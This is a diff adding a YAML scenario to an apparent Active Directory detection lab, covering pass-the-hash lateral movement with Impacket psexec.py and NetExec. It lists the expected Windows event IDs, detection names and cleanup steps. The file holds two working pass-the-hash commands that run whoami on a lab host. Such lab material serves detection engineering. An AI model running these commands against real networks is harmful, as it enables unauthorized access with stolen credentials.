@@ -1,0 +1,33 @@
+id: ADLAB-004
+name: Pass-the-Hash with Impacket PsExec
+technique: T1550.002
+secondary_techniques:
+  - T1021.002
+tactic: lateral-movement
+tool: Impacket psexec.py / NetExec smb -x
+objective: Authenticate to a lab member server with an NTLM hash instead of a plaintext password, then use SMB service creation to execute a command and observe the full lateral-movement telemetry chain.
+destructive: false
+commands:
+  - runner: bash
+    command: psexec.py -hashes :<NTLMHASH> adlab.local/labuser@10.10.10.20 whoami
+  - runner: bash
+    command: nxc smb 10.10.10.20 -u labuser -H <NTLMHASH> -x "cmd /c whoami > C:\\Temp\\ptH.txt"
+expected_telemetry:
+  - source: Windows Security
+    event_id: 4624
+    notes: LogonType 3, AuthenticationPackageName NTLM, LogonProcessName NtLmSsp, KeyLength 0
+  - source: Windows Security
+    event_id: 5140
+    notes: Access to \\WS01\ADMIN$ by labuser
+  - source: Windows System
+    event_id: 7045
+    notes: Service PSEXESVC installed with binary path containing PSEXESVC
+detections:
+  - pass_the_hash_ntlm_logon
+  - smb_admin_share_access
+  - psexec_service_installation
+cleanup:
+  - Optionally delete C:\Temp\ptH.txt on WS01 and remove the PSEXESVC service (the service is removed automatically when psexec exits; nxc creates and removes its own service)
+references:
+  - https://attack.mitre.org/techniques/T1550/002/
+  - https://attack.mitre.org/techniques/T1021/002/
